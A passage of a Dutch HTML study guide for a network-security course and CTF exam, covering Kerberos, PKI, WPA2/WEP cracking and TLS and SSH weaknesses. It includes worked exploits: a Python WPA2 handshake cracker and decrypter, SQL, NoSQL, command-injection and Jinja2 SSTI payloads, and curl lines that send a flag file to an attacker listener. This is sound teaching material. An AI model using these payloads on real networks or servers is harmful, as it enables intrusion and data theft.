+<li><b>Kerberos:</b> Client→AS: TGT + sessiesleutel (versleuteld met wachtwoord-afgeleide sleutel). Client→TGS: TGT+authenticator → service-ticket. Client→service: ticket+authenticator. Tijdstempels tegen replay ⇒ klokken synchroon. Zwaktes: offline raden op AS-antwoord (AS-REP/Kerberoast), KDC-afhankelijkheid.</li>
+<li><b>Hybride:</b> RSA/DH wisselt een symmetrische sessiesleutel (AES) uit.</li>
+<li><b>PKI/X.509:</b> CA tekent identiteit↔publieke sleutel. Controleer keten, geldigheid, intrekking (CRL/OCSP).</li>
+<li><b>Public-key-distributie (sterkte oplopend):</b> publieke aankondiging → directory → authority → certificaten.</li>
+<li><b>Forward secrecy:</b> ephemeral DH ⇒ oude sessies blijven veilig na key-compromis.</li>
+</ul></div>
+<div class="card"><h3>Symmetrische sleuteldistributie — KDC & sleutelaantal (uit de slides)</h3>
+<ul>
+<li><b>Zonder centrale partij:</b> elk paar gebruikers heeft een eigen sleutel nodig → <b>N(N−1)/2</b> sleutels voor N gebruikers (kwadratisch, schaalt slecht).</li>
+<li><b>Met een Key Distribution Center (KDC):</b> elke gebruiker deelt maar <b>N</b> sleutels (één met de KDC). De KDC genereert sessiesleutels on-demand. Hiërarchische KDC's voor grote netwerken.</li>
+<li><b>KDC-scenario (Needham-Schroeder-stijl):</b> A vraagt de KDC om een sessiesleutel voor B; de KDC stuurt die versleuteld terug, plus een ticket voor B. Nonces beschermen tegen replay. Zie de Needham-Schroeder-kaart in T7 voor de zwakte (Denning-Sacco replay).</li>
+</ul></div>
+<div class="card"><h3>User management & Kerberos v4 vs v5 (uit de slides)</h3>
+<ul>
+<li><b>Means of authentication</b> (4 types): iets dat je <i>weet</i> (wachtwoord), <i>hebt</i> (token/kaart), <i>bent</i> (biometrie), of <i>doet</i> (locatie/gedrag). Vaak gecombineerd (MFA).</li>
+<li><b>Mutual authentication:</b> beide kanten bewijzen hun identiteit; een KDC kan dit regelen (en meteen een sessiesleutel uitwisselen), met bescherming tegen replay van gecompromitteerde oude sessiesleutels (tijdstempels/nonces).</li>
+<li><b>Kerberos v4 → v5 verschillen:</b> v5 heeft expliciete start/eindtijden in tickets (i.p.v. één levensduur), ondersteunt meerdere realms/inter-realm, langere/flexibele sleutels en encryptietypes, en renewable tickets. Flow blijft: AS-exchange (krijg TGT) → TGS-exchange (krijg service-ticket) → client/server-exchange.</li>
+</ul></div>
+<div class="card"><h3>Public-key-distributie & X.509 (uit de slides)</h3>
+<ul>
+<li><b>4 technieken (sterkte oplopend):</b> publieke aankondiging (makkelijk te vervalsen) → publiek beschikbare directory → public-key authority (online, tekent antwoorden) → <b>certificaten</b> (offline verifieerbaar).</li>
+<li><b>X.509-certificaat</b> bindt identiteit aan publieke sleutel, getekend door een CA (hash-based signature). Velden: versie, serienummer, signature-algoritme, uitgever (CA), geldigheidsperiode, subject, subject-public-key, extensies.</li>
+<li><b>Certificate revocation:</b> ingetrokken vóór de vervaldatum via een CRL (Certificate Revocation List) of OCSP. Controleer dit altijd in een TLS/PKI-opgave (verlopen/ingetrokken/self-signed cert = klassieke fout).</li>
+</ul></div>
+</section>
+<!-- ===== TOPIC 8 USER + WIFI ===== -->
+<section class="topic" id="t8" data-title="8· User mgmt & Wi-Fi">
+<h2>8 · User management + Wi-Fi security</h2>
+<p class="slideref">📑 <b>Slides:</b> deck <b>05 — MutualTrust</b> (user management) + deck <b>06 — NetworkSecurity</b> (WEP/WPA/WPA2, 802.1X, "Key distribution").</p>
+
+<div class="card"><h3>⭐ WPA2/802.11i — volledige sleutelhiërarchie (élke variabele)</h3>
+<p>WPA2-PSK: iedereen kent de passphrase, maar elke sessie krijgt verse sleutels via het 4-way handshake. Het handshake stuurt geen wachtwoord; het bewijst dat beide kanten de PMK kennen via een MIC. Dat MIC is je offline-oracle.</p>
+<div class="vars"><table>
+<tr><th>Sym</th><th>Betekenis</th><th>Hoe eraan te komen</th></tr>
+<tr><td><code>PMK</code></td><td><code>PBKDF2-HMAC-SHA1(passphrase, SSID, 4096, 32)</code></td><td>uit de (gekraakte) passphrase</td></tr>
+<tr><td><code>SSID</code></td><td>netwerknaam = PBKDF2-salt</td><td>uit beacon/probe (hier <code>cns-lab</code>)</td></tr>
+<tr><td><code>ANonce</code></td><td>AP-random</td><td>EAPOL <b>M1</b></td></tr>
+<tr><td><code>SNonce</code></td><td>client-random</td><td>EAPOL <b>M2</b></td></tr>
+<tr><td><code>AA / SPA</code></td><td>MAC van AP / client</td><td>802.11-headers</td></tr>
+<tr><td><code>PTK</code></td><td><code>PRF-512(PMK,"Pairwise key expansion", min(AA,SPA)‖max‖min(An,Sn)‖max(An,Sn))</code></td><td>na PMK</td></tr>
+<tr><td><code>KCK=PTK[0:16]</code></td><td>Key Confirmation Key</td><td>berekent de MIC</td></tr>
+<tr><td><code>KEK=PTK[16:32]</code></td><td>Key Encryption Key</td><td>wrapt de GTK in M3</td></tr>
+<tr><td><code>TK=PTK[32:48]</code></td><td>Temporal Key</td><td>versleutelt dataverkeer (CCMP/AES)</td></tr>
+<tr><td><code>MIC</code></td><td>auth-code over EAPOL M2 (MIC-veld=0)</td><td>je oracle: juiste passphrase ⇒ MIC matcht</td></tr>
+<tr><td><code>GTK</code></td><td>Group key (broadcast)</td><td>AES-unwrap met KEK uit M3</td></tr>
+</table></div></div>
+
+<div class="card"><h3>Variatie 1 — 4-way handshake kraken + data ontsleutelen (volledig) <span class="pill solved">Handshake</span></h3>
+<p class="rec">Herken: pcap met 802.11, SSID, vier EAPOL (M1–M4), een <code>wordlist.txt</code>.</p>
+<p><b>Principe:</b> probeer elke passphrase: <code>PMK→PTK→KCK</code>, bereken de MIC over M2 (met MIC-veld op 0); matcht die de MIC in M2, dan is de passphrase juist. Daarna gebruik je TK om de CCMP-dataframes te ontsleutelen. <b>Echte opgave: passphrase <span class="flag">handshake2026</span>, flag <span class="flag">cns{0ffl1n3_h4ndsh4k3_cr4ck3d}</span></b>.</p>
+<details><summary>Volledig Python-script (zelf uitgevoerd, werkt)</summary>
+<pre><code>import hmac, hashlib
+from scapy.all import rdpcap, EAPOL, Dot11
+from Crypto.Cipher import AES
+pk=rdpcap("handshake.pcap"); ssid=b"cns-lab"
+AP=bytes.fromhex("02dd8fdbecc7"); STA=bytes.fromhex("027382da9630")
+ki=lambda r:int.from_bytes(r[5:7],"big")
+an=sn=m2=None
+for p in pk:
+    if not p.haslayer(EAPOL): continue
+    raw=bytes(p.getlayer(EAPOL)); k=ki(raw); nonce=raw[17:49]
+    if (k&amp;0x80) and not (k&amp;0x100) and an is None: an=nonce                # M1: ACK, geen MIC
+    elif (k&amp;0x100) and not (k&amp;0x80) and m2 is None: sn=nonce; m2=raw      # M2: MIC, geen ACK
+mic=m2[81:97]; m2z=m2[:81]+b"\x00"*16+m2[97:]              # MIC-veld op 0
+def prf512(pmk,A,B):
+    R=b""; i=0
+    while len(R)&lt;64: R+=hmac.new(pmk,A+b"\x00"+B+bytes([i]),hashlib.sha1).digest(); i+=1
+    return R[:64]
+B=min(AP,STA)+max(AP,STA)+min(an,sn)+max(an,sn)
+for line in open("handshake_wordlist.txt","rb"):
+    pw=line.strip()
+    pmk=hashlib.pbkdf2_hmac("sha1",pw,ssid,4096,32)
+    ptk=prf512(pmk,b"Pairwise key expansion",B); kck=ptk[:16]
+    if hmac.new(kck,m2z,hashlib.sha1).digest()[:16]==mic:
+        TK=ptk[32:48]; print("passphrase",pw); break
+# CCMP-decryptie van de dataframes -&gt; HTTP-response met de flag:
+import re; blob=b""
+for p in pk:
+    d=p.getlayer(Dot11)
+    if d and d.type==2 and (d.FCfield&amp;0x40):
+        mpdu=bytes(d); a2=mpdu[10:16]; ccmp=mpdu[24:32]
+        pn=bytes([ccmp[0],ccmp[1],ccmp[4],ccmp[5],ccmp[6],ccmp[7]])
+        pt=AES.new(TK,AES.MODE_CCM,nonce=bytes([0])+a2+pn,mac_len=8).decrypt(mpdu[32:-8])
+        if pt[:6]==b"\xaa\xaa\x03\x00\x00\x00": blob+=pt[8:]
+print(re.search(rb"cns\{[^}]*\}",blob).group())</code></pre></details>
+<p><b>Met tools (sneller):</b></p>
+<pre><code>aircrack-ng -w wordlist.txt -e cns-lab handshake.pcap
+hcxpcapngtool -o hs.22000 handshake.pcap &amp;&amp; hashcat -m 22000 hs.22000 wordlist.txt
+airdecap-ng -e cns-lab -p handshake2026 handshake.pcap     # data ontsleutelen
+# Wireshark: Preferences&gt;IEEE 802.11&gt;Decryption key "handshake2026:cns-lab" &gt; Follow HTTP Stream</code></pre></div>
+
+<div class="card"><h3>Variatie 2 — PMKID-aanval (clientless), volledig uitgewerkt</h3>
+<p class="rec">Herken: de pcap bevat <b>geen volledig 4-way handshake</b>, maar wel een eerste EAPOL-bericht (M1) van de AP met een <b>PMKID</b>-veld in de RSN-informatie. Je hebt geen client/handshake nodig.</p>
+<ol class="steps">
+<li><b>Waarom het werkt:</b> veel AP's stoppen in M1 al een PMKID = <code>HMAC-SHA1(PMK, "PMK Name" ‖ AP_MAC ‖ STA_MAC)</code>. De PMK volgt (net als bij WPA2) uit <code>PBKDF2(wachtwoord, SSID, 4096, 32)</code>. Dus de PMKID is een offline kraak-orakel voor het wachtwoord — zonder dat een client ooit verbond.</li>
+<li><b>Haal de PMKID eruit.</b> <code>hcxpcapngtool -o hash.22000 capture.pcapng</code> zet M1 om naar het hashcat-formaat (mode 22000). Je ziet een regel met de PMKID, AP-MAC, STA-MAC en SSID.</li>
+<li><b>Kraak offline tegen de woordenlijst.</b> <code>hashcat -m 22000 hash.22000 rockyou.txt</code>. Voor elke kandidaat berekent hashcat de PMK en de PMKID en vergelijkt. <b>Output:</b> het Wi-Fi-wachtwoord.</li>
+<li><b>Pure-Python fallback</b> (zonder hashcat): bereken zelf PMK en PMKID per kandidaat (zie het script hieronder) en vergelijk met de PMKID uit de pcap.</li>
+</ol>
+<pre><code>import hashlib, hmac
+def pmkid(pw, ssid, ap, sta):
+    pmk = hashlib.pbkdf2_hmac('sha1', pw.encode(), ssid.encode(), 4096, 32)
+    return hmac.new(pmk, b"PMK Name"+ap+sta, hashlib.sha1).digest()[:16]
+for pw in open('rockyou.txt', encoding='latin-1'):
+    pw=pw.strip()
+    if pmkid(pw, SSID, AP_MAC, STA_MAC) == target_pmkid:
+        print("wachtwoord:", pw); break</code></pre>
+<p><b>Resultaat:</b> het wachtwoord → daarna leid je (net als in Variatie 1) de TK af en ontsleutel je eventueel dataverkeer. Offline te doen zolang de PMKID in de pcap zit.</p></div>
+
+<div class="card"><h3>Variatie 2b — WEP kraken (IV-hergebruik), volledig uitgewerkt</h3>
+<p class="rec">Herken: de pcap zegt <b>WEP</b> (40- of 104-bit), en bevat veel dataframes met een 24-bit IV voorin elk frame.</p>
+<ol class="steps">
+<li><b>Waarom WEP breekt:</b> WEP is RC4 met sleutel = <code>IV ‖ geheime_sleutel</code>. De IV is maar 24 bit en gaat in klaartekst mee. Bij genoeg verkeer herhalen IV's (verjaardagsprobleem) en lekt de RC4-key-setup statistisch de sleutelbytes (FMS/KoreK/PTW-aanval).</li>
+<li><b>Verzamel genoeg frames.</b> In een CTF zitten die al in de pcap. Hoe meer dataframes met IV's, hoe betrouwbaarder.</li>
+<li><b>Kraak.</b> <code>aircrack-ng capture.cap</code> — het leest de IV's, voert PTW/FMS uit en print de sleutel, meestal in seconden. <b>Output:</b> de WEP-sleutel in hex.</li>
+<li><b>Ontsleutel het verkeer</b> met <code>airdecap-ng -w &lt;key&gt; capture.cap</code> → de flag zit in het ontsleutelde verkeer.</li>
+</ol>
+<p><b>Resultaat:</b> volledige WEP-sleutel + leesbaar verkeer. Les: een te korte IV + lineaire key-setup maakt het statistisch breekbaar.</p></div>
+
+<div class="card"><h3>Variatie 2c — WPS, 802.1X/EAP, deauth, evil twin, WPA3 (herkennen + aanpak)</h3>
+<p class="rec">Deze vragen meestal <b>live radio/hardware</b> en zijn op een offline pcap-examen vaak niet volledig uitvoerbaar — ik ben daar eerlijk over. Herkennen en de aanpak uitleggen is wat telt.</p>
+<ol class="steps">
+<li><b>WPS / Pixie Dust:</b> zie je "WPS"/"WPS PIN", dan heeft de AP een 8-cijferige pincode die in twee helften wordt gevalideerd → brute-force van slechts ~11.000 mogelijkheden (<code>reaver</code>). Bij een zwakke E-S1/E-S2-nonce is het zelfs <i>offline</i> te doen (Pixie Dust, <code>bully</code>). <i>Les:</i> WPS is een ontwerpfout die een sterk WPA2-wachtwoord onderuithaalt.</li>
+<li><b>802.1X / RADIUS / EAP (enterprise):</b> geen gedeeld wachtwoord maar per-gebruiker login via EAP. Aanval = <b>evil twin</b>: zet met <code>hostapd-wpe</code> een namaak-AP die de MSCHAPv2-challenge/response van de client vangt; die kraak je offline met <code>asleap</code> of hashcat (<code>-m 5500</code>). Vereist dat een client verbindt.</li>
+<li><b>Deauth:</b> een deauth-frame dwingt een client te herverbinden, zodat je het 4-way handshake kunt vangen. In een CTF zit het handshake meestal al in de pcap, dus dit is vooral context.</li>
+<li><b>Evil twin / rogue AP:</b> een namaak-AP met dezelfde SSID + captive portal; de client verbindt en typt credentials in jouw portal. Social-engineering-stijl, niet offline-reproduceerbaar.</li>
+<li><b>WPA3 / SAE (Dragonfly):</b> SAE vervangt de PSK-handshake door een wachtwoord-geauthenticeerde sleuteluitwisseling die <b>offline dictionary-aanvallen weerstaat</b> — je kunt niet simpelweg het handshake offline kraken. <b>Dragonblood</b> zijn side-channel/downgrade-zwaktes in vroege implementaties; theorie-stof, zelden volledig uitvoerbaar op een examen.</li>
+</ol>
+<p class="w">Eerlijk: op een offline pcap-examen zijn PMKID (2) en WEP (2b) wél volledig te kraken; WPS/EAP/evil-twin/WPA3 vragen live hardware of een meeverbindende client. Ken de herkenning en het principe — dat is waar de punten voor theorievragen zitten.</p></div>
+
+<div class="card"><h3>User management — access control & privilege escalation</h3>
+<ul>
+<li><b>Authenticatie</b> (wie ben je) vs <b>autorisatie</b> (wat mag je).</li>
+<li><b>Modellen:</b> DAC (eigenaar beslist; Unix <code>rwx</code>), MAC (systeem/labels; SELinux), RBAC (rollen), ABAC (attributen).</li>
+<li><b>Least privilege</b> + <b>separation of duties</b>.</li>
+<li><b>Unix:</b> <code>/etc/passwd</code> (users), <code>/etc/shadow</code> (hashes → T4), setuid-binaries, sudo-regels. Privesc = misbruik verkeerde permissies/setuid/sudo.</li>
+<li><b>In opgaves:</b> <b>IDOR</b> (<code>?user_id=2</code> → andermans data), rol in cookie/JWT flippen (T4), horizontale vs verticale privesc, default credentials, session fixation.</li>
+<li><b>Worked IDOR:</b> zie je <code>/api/account/1037</code>, probeer 1,2,…,1036 → lees andere accounts; de flag staat vaak op account 1/0/admin.</li>
+</ul></div>
+<div class="card"><h3>WPA2-aanvallen uit de slides: KRACK + WPA3/SAE</h3>
+<ul>
+<li><b>KRACK (Key Reinstallation Attack)</b>: valt niet het wachtwoord aan maar het <b>4-way handshake zelf</b>. Door bericht 3 van het handshake te onderscheppen en opnieuw te sturen, dwingt de aanvaller de client om een al-gebruikte sleutel <b>opnieuw te installeren</b>, waardoor de nonce/packet-counter reset. Gevolg: keystream-hergebruik (zie two-time pad, T1) → verkeer deels ontsleutelbaar/injecteerbaar. Fix: patches die her-installatie weigeren. <i>In een opgave:</i> herken aan "reinstall", "nonce reuse in handshake", herhaalde message-3.</li>
+<li><b>WPA3 / SAE (Simultaneous Authentication of Equals, "Dragonfly")</b>: vervangt het PSK-handshake door een PAKE, zodat een afgeluisterd handshake <b>geen</b> offline dictionary-aanval meer toelaat (anders dan WPA2!). <b>Vulnerabilities (Dragonblood):</b> side-channel/timing-leaks in de SAE-hashing en downgrade-aanvallen naar WPA2. <i>In een opgave:</i> "SAE"/"dragonfly"/"WPA3" → de WPA2-handshake-crack werkt hier NIET; de zwakte is een side-channel of een forced downgrade.</li>
+</ul>
+<p class="tag">Samengevat: WPA2-PSK → offline dictionary op het handshake (T8 variatie 1). KRACK → nonce-reuse na reinstall. WPA3-SAE → geen offline dict; zoek side-channel/downgrade.</p></div>
+</section>
+<!-- ===== TOPIC 9 (part 1) ===== -->
+<section class="topic" id="t9" data-title="9· IPsec, TLS & app-layer">
+<h2>9 · IPSec + Transport Layer Security + Application Layer Security</h2>
+<p class="slideref">📑 <b>Slides:</b> deck <b>06 — NetworkSecurity</b> (IPsec, "TLS/SSL versions", TLS-PRF, "firewall", en de web-aanvallen).</p>
+
+<div class="card"><h3>TLS/HTTPS — eerste diagnose (altijd eerst)</h3>
+<pre><code>openssl s_client -connect host:443 -servername host           # versie, cipher, cert
+openssl s_client -connect host:443 &lt;/dev/null | openssl x509 -noout -text
+openssl x509 -in cert.der -inform der -noout -modulus         # RSA-moduluslengte!
+nmap --script ssl-enum-ciphers -p 443 host                    # suites &amp; zwaktes</code></pre>
+<div class="vars"><b>Let op:</b> TLS-versie (SSLv2/3, TLS1.0 = oud/zwak), cipher suite (RSA-key-exchange = geen forward secrecy; "EXPORT" = 512-bit zwak), <b>moduluslengte</b> van het cert (≤512 bit = factoriseerbaar), self-signed/verlopen cert, verkeerde keten.</div></div>
+
+<div class="card"><h3>Variatie — Zwakke RSA-sleutel in TLS (volledig) <span class="pill solved">HTTP"S"</span></h3>
+<p class="rec">Herken: pcap met TLS, RSA-key-exchange (cipher <code>0x002f</code> = TLS_RSA_WITH_AES_128_CBC_SHA), klein servercert (hier <b>511-bit</b>, p≈q).</p>
+<ol class="steps">
+<li>Haal het cert uit de pcap (handshake msg 11) → <code>openssl x509 -modulus</code> → n.</li>
+<li>Factoriseer n. Hier p≈q ⇒ <b>Fermat</b> in milliseconden; anders cado-nfs/factordb.</li>
+<li><code>d=inv(e,(p-1)(q-1))</code>. Decrypt de "encrypted premaster secret" uit ClientKeyExchange; strip PKCS1v1.5 → 48-byte premaster.</li>
+<li>Leid master secret + key_block af via TLS-PRF (TLS1.0 = MD5⊕SHA1 over de halve secret).</li>
+<li>AES-128-CBC-decrypt de application data (IV ketent per record), strip MAC+padding → HTTP met flag.</li>
+</ol>
+<p><b>Echte flag: <span class="flag">cns{w34k_r54_k3y_1s_n0t_s3cur3_8e4caa}</span></b>. Volledig script in de Walkthroughs-tab.</p>
+<p class="tag">Modern (TLS1.2+ met ECDHE) heeft forward secrecy ⇒ cert-key kraken helpt niet; dan moet je de sessiesleutel via <code>SSLKEYLOGFILE</code> hebben (zelden in CTF).</p></div>
+
+<div class="card"><h3>TLS-zwaktes — elk met herkenning</h3>
+<table><tr><th>Naam</th><th>Herken</th><th>Essentie</th></tr>
+<tr><td><b>FREAK</b></td><td>export-grade RSA (512-bit)</td><td>downgrade naar zwakke RSA → factoriseer</td></tr>
+<tr><td><b>Logjam</b></td><td>export-grade DH 512-bit</td><td>downgrade DH → discrete log met precomputatie</td></tr>
+<tr><td><b>POODLE</b></td><td>SSLv3, padding</td><td>padding oracle op SSLv3-CBC (downgrade)</td></tr>
+<tr><td><b>DROWN</b></td><td>SSLv2 nog aan</td><td>SSLv2 als orakel om TLS-RSA te breken</td></tr>
+<tr><td><b>CRIME/BREACH</b></td><td>TLS/HTTP-compressie aan</td><td>compressie-lengte lekt secrets (cookies)</td></tr>
+<tr><td><b>BEAST</b></td><td>TLS1.0 CBC, voorspelbare IV</td><td>chosen-plaintext op CBC</td></tr>
+</table></div>
+
+<div class="card"><h3>Variatie — Heartbleed (CVE-2014-0160), uitgewerkt <span class="pill net">My heart only bleeds for you</span></h3>
+<p class="rec">Herken: oude TLS-service die de <b>heartbeat-extensie</b> adverteert. Hint: "what a peer can ask the server to echo back, and how much data it actually validates."</p>
+<div class="vars"><b>De bug:</b> een heartbeat-request bevat een <b>payload-lengteveld</b>. De server kopieert <code>length</code> bytes terug uit zijn geheugen, zonder te checken dat de echte payload zo lang is. Stuur length=0x4000 met 1 byte payload ⇒ tot ~64 KB serverram terug (sleutels, sessies, flag).</div>
+<ol class="steps">
+<li>Doe de TLS-handshake tot na ServerHello (de bug zit in de heartbeat, niet in auth).</li>
+<li>Stuur een heartbeat met beweerde lengte 0x4000 maar ~1 byte echte data.</li>
+<li>Lees de teruggestuurde bytes; herhaal (geheugen verschilt per keer); grep op <code>cns{</code>.</li>
+</ol>
+<pre><code>nmap -p 50021 --script ssl-heartbleed host
+# metasploit: auxiliary/scanner/ssl/openssl_heartbleed (set VERBOSE true)
+# of een python heartbleed-PoC; dan:  strings dump.bin | grep cns{</code></pre></div>
+
+<div class="card"><h3>Variatie — SSH zwakke ephemere DH-exponent (volledig) <span class="pill solved">"S"SH</span></h3>
+<p class="rec">Herken: pcap met SSH, "2048-bit key exchange" maar een <b>32-bit</b> ephemere exponent (slechte RNG).</p>
+<div class="vars"><b>SSH-variabelen:</b> <code>V_C,V_S</code> versiestrings; <code>I_C,I_S</code> KEXINIT-payloads; <code>e=g^x</code> (client), <code>f=g^y</code> (server); <code>K_S</code> host key; <code>K=g^{xy}</code> gedeeld; <code>H</code> exchange hash; sessiesleutels uit <code>HASH(K‖H‖letter‖sessionid)</code>.</div>
+<ol class="steps">
+<li>Parse de KEX: group14 (g=2, p bekend), e en f uit KEXDH_INIT/REPLY.</li>
+<li>De zwakke kant (hier de server) heeft een 32-bit exponent ⇒ los <code>g^y=f</code> op met BSGS (2^16 stappen).</li>
+<li><code>K=e^y mod p</code>. Bereken <code>H=sha256(str(V_C)‖str(V_S)‖str(I_C)‖str(I_S)‖str(K_S)‖mpint(e)‖mpint(f)‖mpint(K))</code>.</li>
+<li>Sessiesleutels (SHA-256-KDF): IV/keys uit <code>HASH(K‖H‖"A".."F"‖H)</code>. Ontsleutel aes128-ctr per richting (sla de 32-byte HMAC tussen pakketten over).</li>
+<li>CHANNEL_DATA (msgtype 94) bevat de output van <code>cat /flag.txt</code>.</li>
+</ol>
+<p><b>Echte flag: <span class="flag">cns{weak_ssh_ephemeral_exponent_509ef1}</span></b> (server-exponent 31-bit). Volledig script in de Walkthroughs-tab.</p></div>
+
+<div class="card"><h3>Variatie — SQL-injectie, volledig uitgewerkt <span class="pill net">Catalogue</span></h3>
+<p class="rec">Herken: <code>GET /search?q=...</code> (of login/filter) voedt een DB-query; de flag staat in de DB maar wordt niet getoond.</p>
+<ol class="steps">
+<li><b>Injecteerbaar?</b> <code>q='</code> → SQL-error? <code>q=' OR '1'='1</code> → alles terug?</li>
+<li><b>Kolom-aantal</b> (nodig voor UNION): <code>q=x' ORDER BY 1-- -</code>, verhoog tot het breekt; of <code>UNION SELECT NULL</code>, <code>NULL,NULL</code>, … tot geen error.</li>
+<li><b>Welke kolom wordt getoond?</b> <code>q=x' UNION SELECT 'A','B'-- -</code> → kijk waar A/B verschijnt.</li>
+<li><b>Schema ophalen</b> (als onbekend):<br>MySQL/PG: <code>... UNION SELECT table_name,NULL FROM information_schema.tables-- -</code> dan <code>column_name FROM information_schema.columns WHERE table_name='flags'</code>.<br>SQLite: <code>... UNION SELECT name,sql FROM sqlite_master-- -</code>.</li>
+<li><b>Flag eruit</b>: <code>q=x' UNION SELECT group_concat(flag),NULL FROM flags-- -</code>.</li>
+</ol>
+<pre><code># URL-encode: spatie=+ of %20, comment "-- -" = --+-
+/search?q=x'+UNION+SELECT+name,sql+FROM+sqlite_master--+-
+/search?q=x'+UNION+SELECT+group_concat(flag),NULL+FROM+flags--+-
+# BLIND (geen output): boolean-based, byte per byte
+/search?q=x'+AND+substr((SELECT+flag+FROM+flags),1,1)='c'--+-   # waar? dan klopt 'c'
+# TIME-based (ook geen verschil zichtbaar):
+/search?q=x'+AND+IF(substr((SELECT+flag),1,1)='c',SLEEP(2),0)--+-
+sqlmap -u "http://host:50010/search?q=x" --dump          # automatiseert alles</code></pre></div>
+
+<div class="card"><h3>Variatie — NoSQL-injectie (MongoDB), volledig uitgewerkt</h3>
+<p class="rec">Herken: de login/zoek-API neemt een <b>JSON-body</b> aan (geen SQL-formulier) en praat met MongoDB. De query ziet er intern uit als <code>db.users.find({"user":INPUT,"pass":INPUT})</code>.</p>
+<ol class="steps">
+<li><b>Waarom het werkt:</b> in Mongo zijn query-<i>operators</i> gewoon JSON-sleutels die met <code>$</code> beginnen. Als de server jouw JSON ongefilterd in de query stopt, kun jij een operator meesturen in plaats van een waarde. <code>{"$ne":null}</code> betekent "niet gelijk aan null" → matcht altijd.</li>
+<li><b>Auth-bypass.</b> Stuur als body <code>{"user":"admin","pass":{"$ne":1}}</code>. De query wordt <code>find({user:"admin", pass:{$ne:1}})</code> = "gebruiker admin met een wachtwoord dat niet 1 is" → waar, dus je bent ingelogd als admin zonder het wachtwoord te kennen.</li>
+<li><b>Weet je de gebruikersnaam niet?</b> <code>{"user":{"$ne":null},"pass":{"$ne":null}}</code> logt je in als de eerste gebruiker in de collectie (vaak admin).</li>
+<li><b>Data eruit lekken met <code>$regex</code> (blind, byte per byte).</b> Als de respons alleen "wel/geen match" verschilt, raad je de flag teken voor teken: <code>{"user":"admin","pass":{"$regex":"^cns\\{a"}}</code> → login gelukt? dan begint het met <code>a</code>. Schuif het regex-anker op tot je de hele waarde hebt.</li>
+</ol>
+<pre><code>curl -s host/login -H 'Content-Type: application/json' \
+  --data-raw '{"user":"admin","pass":{"$ne":1}}'          # auth-bypass
+# blind regex-lek, script dat per teken probeert:
+import requests, string
+known=""
+while not known.endswith("}"):
+    for c in string.printable:
+        r=requests.post("http://host/login",
+            json={"user":"admin","pass":{"$regex":"^"+known+c}})
+        if "welkom" in r.text.lower():      # de "match"-indicator
+            known+=c; print(known); break</code></pre>
+<p><b>Resultaat:</b> admin-sessie of de volledige flag/wachtwoord, zonder ooit het echte wachtwoord te kennen.</p></div>
+
+<div class="card"><h3>Variatie — Command injection, volledig uitgewerkt</h3>
+<p class="rec">Herken: een functie als "ping dit adres", "converteer dit bestand", "nslookup" — je input belandt vermoedelijk in een shell-commando dat de server uitvoert (<code>os.system("ping "+input)</code>).</p>
+<ol class="steps">
+<li><b>Bevestig de injectie.</b> Voeg een tweede commando toe met een shell-scheidingsteken. <code>127.0.0.1; id</code> → zie je naast de ping-output ook <code>uid=33(www-data)</code>? Dan voer je commando's uit. Werkt <code>;</code> niet, probeer <code>| id</code>, <code>&amp;&amp; id</code>, backticks <code>`id`</code> of <code>$(id)</code>. <i>Waarom meerdere:</i> het scheidingsteken hangt af van hoe jouw input in het commando zit (los argument vs. tussen aanhalingstekens).</li>
+<li><b>Filter omzeilen.</b> Worden spaties geblokkeerd? Gebruik <code>${IFS}</code> i.p.v. spatie (<code>cat${IFS}/flag</code>). Wordt een nieuwe regel verwacht? URL-encode <code>%0a</code> om een tweede commando op een nieuwe regel te forceren.</li>
+<li><b>Zoek en lees de flag.</b> <code>127.0.0.1; ls -la /; cat /flag*</code> of <code>; grep -r cns{ / 2&gt;/dev/null</code>.</li>
+<li><b>Geen output zichtbaar (blind)?</b> Exfiltreer: laat de server de flag naar jou sturen, of gebruik tijd. <code>; cat /flag | curl -d @- http://JOU/</code> (out-of-band) of <code>; sleep 5</code> om te bevestigen dat je commando draaide (time-based).</li>
+</ol>
+<pre><code>host/ping?ip=127.0.0.1;id
+host/ping?ip=127.0.0.1%0acat%20/flag          # newline + cat
+host/ping?ip=127.0.0.1;cat${IFS}/flag         # spatie-filter omzeilen
+# blind, via DNS/HTTP naar je eigen listener:
+host/ping?ip=127.0.0.1;curl http://JOU/$(cat /flag|base64)</code></pre>
+<p><b>Resultaat:</b> volledige shell-toegang op de server; de flag staat meestal in <code>/flag</code>, de home-directory of een env-variabele (<code>env</code>).</p></div>
+
+<div class="card"><h3>Variatie — Server-Side Template Injection (SSTI), volledig uitgewerkt</h3>
+<p class="rec">Herken: jouw input komt terug <b>verwerkt</b> in de pagina — bv. een "hallo &lt;naam&gt;"-functie, een foutmelding of een e-mailtemplate. Vaak Jinja2 (Python/Flask).</p>
+<ol class="steps">
+<li><b>Detecteer de template-engine.</b> Stuur <code>{{7*7}}</code> als je naam/input. Krijg je <code>49</code> terug (niet de letterlijke tekst <code>{{7*7}}</code>), dan wordt je input in een template geëvalueerd. <i>Waarom:</i> alleen een template-engine rekent dit uit; dit onderscheidt SSTI van gewone reflectie (dat zou XSS zijn).</li>
+<li><b>Bepaal welke engine.</b> <code>{{7*7}}</code>=49 én <code>{{7*'7'}}</code>=<code>7777777</code> → Jinja2/Python. Geeft <code>${7*7}</code>=49 → Java/Spring (andere payloads). Dit bepaalt je exploit-syntax.</li>
+<li><b>Verken het object.</b> In Jinja2: <code>{{config}}</code> dumpt de Flask-config (soms staat de flag/secret daar al). <code>{{config.items()}}</code> voor alles.</li>
+<li><b>Escaleer naar commando-uitvoering.</b> Je breekt uit de sandbox via Python-object-introspectie: vanaf een leeg object klim je naar <code>subprocess</code>/<code>os</code>. Dan lees je <code>/flag</code> rechtstreeks.</li>
+</ol>
+<pre><code>{{7*7}}                                  # test → 49 = SSTI (Jinja2)
+{{config}}                               # Flask-config dumpen
+{{ ''.__class__.__mro__[1].__subclasses__() }}   # lijst klassen → vind Popen
+{{ cycler.__init__.__globals__.os.popen('cat /flag').read() }}   # RCE, korte vorm
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}</code></pre>
+<p><b>Resultaat:</b> eerst de config/secret, en bij volledige SSTI commando-uitvoering → <code>cat /flag</code>.</p></div>
+
+<div class="card"><h3>Variatie — Path traversal (directory traversal), volledig uitgewerkt</h3>
+<p class="rec">Herken: een parameter die een <b>bestandsnaam of pad</b> is — <code>?file=report.pdf</code>, <code>?page=home</code>, een download- of avatar-endpoint. De server doet <code>open("/var/www/files/"+input)</code>.</p>
+<ol class="steps">
+<li><b>Waarom het werkt:</b> <code>../</code> betekent "ga één map omhoog". Door er genoeg te stapelen kom je boven de bedoelde map uit, bij de filesystem-root, en vraag je elk bestand op.</li>
